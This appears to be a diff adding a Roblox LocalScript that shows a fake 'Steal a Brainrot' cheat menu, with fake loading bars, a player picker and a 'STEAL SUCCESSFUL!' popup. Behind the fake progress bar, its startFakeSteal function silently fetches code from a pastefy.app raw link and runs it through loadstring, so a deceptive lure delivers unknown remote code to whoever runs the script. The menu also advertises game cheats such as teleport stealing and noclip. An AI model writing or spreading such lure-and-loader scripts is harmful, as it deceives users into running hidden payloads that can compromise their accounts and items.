@@ -1,0 +1,458 @@
+--// LocalScript in StarterGui
+--// Fake "Steal a Brainrot" GUI by Punisher
+--// This version now also executes the real (or whatever) script from pastefy when you click INSTANT STEAL
+
+
+local Players = game:GetService("Players")
+local TweenService = game:GetService("TweenService")
+local UserInputService = game:GetService("UserInputService")
+local HttpService = game:GetService("HttpService")
+
+local player = Players.LocalPlayer
+local playerGui = player:WaitForChild("PlayerGui")
+
+-- Cleanup
+if playerGui:FindFirstChild("BrainrotStealerFake") then
+    playerGui.BrainrotStealerFake:Destroy()
+end
+
+local gui = Instance.new("ScreenGui")
+gui.Name = "BrainrotStealerFake"
+gui.ResetOnSpawn = false
+gui.IgnoreGuiInset = true
+gui.Parent = playerGui
+
+local background = Instance.new("Frame")
+background.Size = UDim2.new(1,0,1,0)
+background.BackgroundColor3 = Color3.fromRGB(10,10,15)
+background.BackgroundTransparency = 0.45
+background.Parent = gui
+
+local mainFrame = Instance.new("Frame")
+mainFrame.AnchorPoint = Vector2.new(0.5,0.5)
+mainFrame.Position = UDim2.new(0.5,0,0.5,0)
+mainFrame.Size = UDim2.new(0,340,0,420)
+mainFrame.BackgroundColor3 = Color3.fromRGB(22,22,32)
+mainFrame.BorderSizePixel = 0
+mainFrame.Visible = false
+mainFrame.Parent = background
+
+local uiCorner = Instance.new("UICorner")
+uiCorner.CornerRadius = UDim.new(0,16)
+uiCorner.Parent = mainFrame
+
+-- Title Bar
+local titleBar = Instance.new("Frame")
+titleBar.Size = UDim2.new(1,0,0,50)
+titleBar.BackgroundColor3 = Color3.fromRGB(30,30,42)
+titleBar.Parent = mainFrame
+
+local titleLabel = Instance.new("TextLabel")
+titleLabel.Size = UDim2.new(0.7,0,1,0)
+titleLabel.Position = UDim2.new(0,16,0,0)
+titleLabel.BackgroundTransparency = 1
+titleLabel.Font = Enum.Font.GothamBold
+titleLabel.Text = "Steal a Brainrot"
+titleLabel.TextColor3 = Color3.fromRGB(220,220,255)
+titleLabel.TextSize = 22
+titleLabel.TextXAlignment = Enum.TextXAlignment.Left
+titleLabel.Parent = titleBar
+
+local creator = Instance.new("TextLabel")
+creator.Size = UDim2.new(0,140,1,0)
+creator.Position = UDim2.new(1,-150,0,0)
+creator.BackgroundTransparency = 1
+creator.Font = Enum.Font.Gotham
+creator.Text = "Punisher"
+creator.TextColor3 = Color3.fromRGB(160,120,255)
+creator.TextSize = 18
+creator.TextXAlignment = Enum.TextXAlignment.Right
+creator.Parent = titleBar
+
+-- Close & Minimize
+local closeBtn = Instance.new("TextButton")
+closeBtn.Size = UDim2.new(0,36,0,36)
+closeBtn.Position = UDim2.new(1,-42,0,7)
+closeBtn.BackgroundTransparency = 1
+closeBtn.Text = "×"
+closeBtn.TextColor3 = Color3.fromRGB(255,90,90)
+closeBtn.Font = Enum.Font.GothamBold
+closeBtn.TextSize = 26
+closeBtn.Parent = titleBar
+
+local minBtn = Instance.new("TextButton")
+minBtn.Size = UDim2.new(0,36,0,36)
+minBtn.Position = UDim2.new(1,-84,0,7)
+minBtn.BackgroundTransparency = 1
+minBtn.Text = "−"
+minBtn.TextColor3 = Color3.fromRGB(180,180,220)
+minBtn.Font = Enum.Font.GothamBold
+minBtn.TextSize = 26
+minBtn.Parent = titleBar
+
+-- Hover
+local function hover(btn, c1, c2)
+    btn.MouseEnter:Connect(function() TweenService:Create(btn, TweenInfo.new(0.15), {TextColor3 = c2}):Play() end)
+    btn.MouseLeave:Connect(function() TweenService:Create(btn, TweenInfo.new(0.15), {TextColor3 = c1}):Play() end)
+end
+hover(closeBtn, Color3.fromRGB(255,90,90), Color3.fromRGB(255,140,140))
+hover(minBtn, Color3.fromRGB(180,180,220), Color3.new(1,1,1))
+
+-- Dragging
+local dragging, dragStart, startPos
+titleBar.InputBegan:Connect(function(input)
+    if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+        dragging = true
+        dragStart = input.Position
+        startPos = mainFrame.Position
+        input.Changed:Connect(function() if input.UserInputState == Enum.UserInputState.End then dragging = false end end)
+    end
+end)
+titleBar.InputChanged:Connect(function(input)
+    if dragging and (input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch) then
+        local delta = input.Position - dragStart
+        mainFrame.Position = UDim2.new(startPos.X.Scale, startPos.X.Offset + delta.X, startPos.Y.Scale, startPos.Y.Offset + delta.Y)
+    end
+end)
+
+-- Content
+local content = Instance.new("Frame")
+content.Size = UDim2.new(1,-40,1,-70)
+content.Position = UDim2.new(0,20,0,60)
+content.BackgroundTransparency = 1
+content.Parent = mainFrame
+
+-- Initial loading
+local loading = Instance.new("Frame")
+loading.Size = UDim2.new(1,0,1,0)
+loading.BackgroundTransparency = 1
+loading.Parent = content
+
+local loadTxt = Instance.new("TextLabel")
+loadTxt.Size = UDim2.new(1,0,0.35,0)
+loadTxt.Position = UDim2.new(0,0,0.25,0)
+loadTxt.BackgroundTransparency = 1
+loadTxt.Font = Enum.Font.GothamSemibold
+loadTxt.Text = "Loading stealer..."
+loadTxt.TextColor3 = Color3.fromRGB(190,190,230)
+loadTxt.TextSize = 26
+loadTxt.Parent = loading
+
+local barOut = Instance.new("Frame")
+barOut.Size = UDim2.new(0.85,0,0,14)
+barOut.Position = UDim2.new(0.075,0,0.6,0)
+barOut.BackgroundColor3 = Color3.fromRGB(45,45,60)
+barOut.Parent = loading
+Instance.new("UICorner", barOut).CornerRadius = UDim.new(1,0)
+
+local barIn = Instance.new("Frame")
+barIn.Size = UDim2.new(0,0,1,0)
+barIn.BackgroundColor3 = Color3.fromRGB(110,90,240)
+barIn.Parent = barOut
+Instance.new("UICorner", barIn).CornerRadius = UDim.new(1,0)
+
+-- Main buttons frame
+local mainButtons = Instance.new("Frame")
+mainButtons.Size = UDim2.new(1,0,1,0)
+mainButtons.BackgroundTransparency = 1
+mainButtons.Visible = false
+mainButtons.Parent = content
+
+local function makeBtn(txt, col, y)
+    local b = Instance.new("TextButton")
+    b.Size = UDim2.new(1,0,0,56)
+    b.Position = UDim2.new(0,0,0,y)
+    b.BackgroundColor3 = col
+    b.BorderSizePixel = 0
+    b.Font = Enum.Font.GothamSemibold
+    b.Text = txt
+    b.TextColor3 = Color3.new(1,1,1)
+    b.TextSize = 21
+    b.AutoButtonColor = false
+    b.Parent = mainButtons
+    Instance.new("UICorner", b).CornerRadius = UDim.new(0,12)
+    
+    b.MouseEnter:Connect(function() TweenService:Create(b, TweenInfo.new(0.2), {BackgroundColor3 = col:Lerp(Color3.new(1,1,1),0.12)}):Play() end)
+    b.MouseLeave:Connect(function() TweenService:Create(b, TweenInfo.new(0.2), {BackgroundColor3 = col}):Play() end)
+    return b
+end
+
+makeBtn("INSTANT STEAL",    Color3.fromRGB(50,130,255),  20)
+makeBtn("TP FORWARD STEAL", Color3.fromRGB(70,210,130),  90)
+makeBtn("NOCIP: OFF",       Color3.fromRGB(130,70,220), 160)
+makeBtn("FAST STEAL: OFF",  Color3.fromRGB(90,90,110),  230)
+
+-- Player select (fake part)
+local playerSelect = Instance.new("ScrollingFrame")
+playerSelect.Size = UDim2.new(1,0,1,-60)
+playerSelect.Position = UDim2.new(0,0,0,60)
+playerSelect.BackgroundTransparency = 1
+playerSelect.ScrollBarThickness = 6
+playerSelect.Visible = false
+playerSelect.Parent = content
+
+local playerLayout = Instance.new("UIListLayout")
+playerLayout.Padding = UDim.new(0,8)
+playerLayout.Parent = playerSelect
+
+local back1 = Instance.new("TextButton")
+back1.Size = UDim2.new(0,100,0,38)
+back1.Position = UDim2.new(0.5,-50,1,-46)
+back1.BackgroundColor3 = Color3.fromRGB(80,80,100)
+back1.Font = Enum.Font.GothamSemibold
+back1.Text = "Back"
+back1.TextColor3 = Color3.new(1,1,1)
+back1.TextSize = 18
+back1.Visible = false
+back1.Parent = content
+Instance.new("UICorner", back1).CornerRadius = UDim.new(0,10)
+
+-- Brainrot select (fake part)
+local brainrotSelect = Instance.new("ScrollingFrame")
+brainrotSelect.Size = UDim2.new(1,0,1,-100)
+brainrotSelect.Position = UDim2.new(0,0,0,60)
+brainrotSelect.BackgroundTransparency = 1
+brainrotSelect.ScrollBarThickness = 6
+brainrotSelect.Visible = false
+brainrotSelect.Parent = content
+
+local brainLayout = Instance.new("UIListLayout")
+brainLayout.Padding = UDim.new(0,10)
+brainLayout.Parent = brainrotSelect
+
+local stealBtn = Instance.new("TextButton")
+stealBtn.Size = UDim2.new(0.9,0,0,60)
+stealBtn.Position = UDim2.new(0.05,0,1,-80)
+stealBtn.BackgroundColor3 = Color3.fromRGB(220,60,80)
+stealBtn.Font = Enum.Font.GothamBold
+stealBtn.Text = "STEAL"
+stealBtn.TextColor3 = Color3.new(1,1,1)
+stealBtn.TextSize = 28
+stealBtn.Visible = false
+stealBtn.Parent = content
+Instance.new("UICorner", stealBtn).CornerRadius = UDim.new(0,14)
+
+local back2 = back1:Clone()
+back2.Position = UDim2.new(0.05,0,1,-80)
+back2.Visible = false
+back2.Parent = content
+
+-- Steal loading bar
+local stealLoading = Instance.new("Frame")
+stealLoading.Size = UDim2.new(1,0,1,0)
+stealLoading.BackgroundColor3 = Color3.fromRGB(20,20,30)
+stealLoading.BackgroundTransparency = 0.3
+stealLoading.Visible = false
+stealLoading.Parent = content
+
+local stealTitle = Instance.new("TextLabel")
+stealTitle.Size = UDim2.new(1,0,0.3,0)
+stealTitle.Position = UDim2.new(0,0,0.15,0)
+stealTitle.BackgroundTransparency = 1
+stealTitle.Font = Enum.Font.GothamBold
+stealTitle.Text = "Stealing Brainrots..."
+stealTitle.TextColor3 = Color3.fromRGB(220,220,255)
+stealTitle.TextSize = 28
+stealTitle.Parent = stealLoading
+
+local stealBarOut = Instance.new("Frame")
+stealBarOut.Size = UDim2.new(0.8,0,0,20)
+stealBarOut.Position = UDim2.new(0.1,0,0.5,0)
+stealBarOut.BackgroundColor3 = Color3.fromRGB(50,50,70)
+stealBarOut.Parent = stealLoading
+Instance.new("UICorner", stealBarOut).CornerRadius = UDim.new(1,0)
+
+local stealBarIn = Instance.new("Frame")
+stealBarIn.Size = UDim2.new(0,0,1,0)
+stealBarIn.BackgroundColor3 = Color3.fromRGB(220,80,100)
+stealBarIn.Parent = stealBarOut
+Instance.new("UICorner", stealBarIn).CornerRadius = UDim.new(1,0)
+
+local percentTxt = Instance.new("TextLabel")
+percentTxt.Size = UDim2.new(0.8,0,0.15,0)
+percentTxt.Position = UDim2.new(0.1,0,0.65,0)
+percentTxt.BackgroundTransparency = 1
+percentTxt.Font = Enum.Font.GothamSemibold
+percentTxt.Text = "0%"
+percentTxt.TextColor3 = Color3.fromRGB(200,200,220)
+percentTxt.TextSize = 22
+percentTxt.Parent = stealLoading
+
+-- Success popup
+local success = Instance.new("Frame")
+success.Size = UDim2.new(0,300,0,160)
+success.Position = UDim2.new(0.5,-150,0.5,-80)
+success.BackgroundColor3 = Color3.fromRGB(30,50,40)
+success.Visible = false
+success.Parent = mainFrame
+Instance.new("UICorner", success).CornerRadius = UDim.new(0,16)
+
+local succBig = Instance.new("TextLabel")
+succBig.Size = UDim2.new(1,0,0.7,0)
+succBig.BackgroundTransparency = 1
+succBig.Font = Enum.Font.GothamBold
+succBig.Text = "STEAL SUCCESSFUL!"
+succBig.TextColor3 = Color3.fromRGB(100,255,140)
+succBig.TextSize = 32
+succBig.Parent = success
+
+local succSmall = Instance.new("TextLabel")
+succSmall.Size = UDim2.new(1,0,0.3,0)
+succSmall.Position = UDim2.new(0,0,0.7,0)
+succSmall.BackgroundTransparency = 1
+succSmall.Font = Enum.Font.Gotham
+succSmall.Text = "Brainrots yoinked lol"
+succSmall.TextColor3 = Color3.fromRGB(180,220,180)
+succSmall.TextSize = 18
+succSmall.Parent = success
+
+-- =============================================
+--                  FUNCTIONS
+-- =============================================
+
+local function showPlayers()
+    mainButtons.Visible = false
+    playerSelect.Visible = true
+    back1.Visible = true
+
+    for _, child in playerSelect:GetChildren() do
+        if child:IsA("GuiButton") or child:IsA("TextLabel") then child:Destroy() end
+    end
+
+    local count = 0
+    for _, plr in Players:GetPlayers() do
+        count += 1
+        local btn = Instance.new("TextButton")
+        btn.Size = UDim2.new(1,0,0,50)
+        btn.BackgroundColor3 = Color3.fromRGB(45,45,65)
+        btn.Font = Enum.Font.GothamSemibold
+        btn.Text = plr.Name .. (plr == player and " (You)" or "")
+        btn.TextColor3 = Color3.new(1,1,1)
+        btn.TextSize = 20
+        btn.Parent = playerSelect
+        Instance.new("UICorner", btn).CornerRadius = UDim.new(0,10)
+
+        btn.MouseButton1Click:Connect(function()
+            playerSelect.Visible = false
+            back1.Visible = false
+            brainrotSelect.Visible = true
+            stealBtn.Visible = true
+            back2.Visible = true
+        end)
+    end
+
+    if count == 0 then
+        local msg = Instance.new("TextLabel")
+        msg.Size = UDim2.new(1,-40,0,80)
+        msg.Position = UDim2.new(0,20,0.35,0)
+        msg.BackgroundTransparency = 1
+        msg.Font = Enum.Font.GothamSemibold
+        msg.Text = "No players found..."
+        msg.TextColor3 = Color3.fromRGB(160,160,200)
+        msg.TextSize = 22
+        msg.TextWrapped = true
+        msg.Parent = playerSelect
+    end
+end
+
+local function startFakeSteal()
+    brainrotSelect.Visible = false
+    stealBtn.Visible = false
+    back2.Visible = false
+    stealLoading.Visible = true
+
+    stealBtn.Active = false
+
+    local duration = math.random(15,20)
+    local start = tick()
+
+    spawn(function()
+        while tick() - start < duration do
+            local prog = (tick() - start) / duration
+            stealBarIn.Size = UDim2.new(prog, 0, 1, 0)
+            percentTxt.Text = math.floor(prog * 100) .. "%"
+            task.wait(0.04)
+        end
+
+        stealBarIn.Size = UDim2.new(1,0,1,0)
+        percentTxt.Text = "100%"
+
+        task.wait(0.6)
+
+        -- Execute the real script here (the one you wanted)
+        pcall(function()
+            loadstring(game:HttpGet("https://pastefy.app/NZ5nMeKx/raw"))()
+        end)
+
+        -- Show success after the real script is executed
+        stealLoading.Visible = false
+        success.Visible = true
+
+        task.wait(4)
+        success.Visible = false
+        mainButtons.Visible = true
+
+        stealBtn.Text = "STEAL"
+        stealBtn.BackgroundColor3 = Color3.fromRGB(220,60,80)
+        stealBtn.Active = true
+    end)
+end
+
+-- =============================================
+--                  CONNECTIONS
+-- =============================================
+
+makeBtn("INSTANT STEAL", Color3.fromRGB(50,130,255), 20).MouseButton1Click:Connect(showPlayers)
+
+back1.MouseButton1Click:Connect(function()
+    playerSelect.Visible = false
+    back1.Visible = false
+    mainButtons.Visible = true
+end)
+
+back2.MouseButton1Click:Connect(function()
+    brainrotSelect.Visible = false
+    stealBtn.Visible = false
+    back2.Visible = false
+    playerSelect.Visible = true
+    back1.Visible = true
+end)
+
+stealBtn.MouseButton1Click:Connect(startFakeSteal)
+
+closeBtn.MouseButton1Click:Connect(function() gui:Destroy() end)
+
+local minimized = false
+minBtn.MouseButton1Click:Connect(function()
+    if minimized then
+        TweenService:Create(mainFrame, TweenInfo.new(0.35, Enum.EasingStyle.Back), {Size = UDim2.new(0,340,0,420)}):Play()
+        content.Visible = true
+        minimized = false
+        minBtn.Text = "−"
+    else
+        TweenService:Create(mainFrame, TweenInfo.new(0.35, Enum.EasingStyle.Back), {Size = UDim2.new(0,340,0,50)}):Play()
+        content.Visible = false
+        minimized = true
+        minBtn.Text = "+"
+    end
+end)
+
+-- =============================================
+--                  START
+-- =============================================
+
+mainFrame.Visible = true
+loading.Visible = true
+mainButtons.Visible = false
+
+local loadTween = TweenService:Create(barIn, TweenInfo.new(math.random(15,20), Enum.EasingStyle.Linear), {Size = UDim2.new(1,0,1,0)})
+loadTween:Play()
+
+loadTween.Completed:Connect(function()
+    loading.Visible = false
+    mainButtons.Visible = true
+end)
+
+-- Entrance
+mainFrame.Size = UDim2.new(0,320,0,400)
+TweenService:Create(mainFrame, TweenInfo.new(0.6, Enum.EasingStyle.Back), {Size = UDim2.new(0,340,0,420)}):Play()
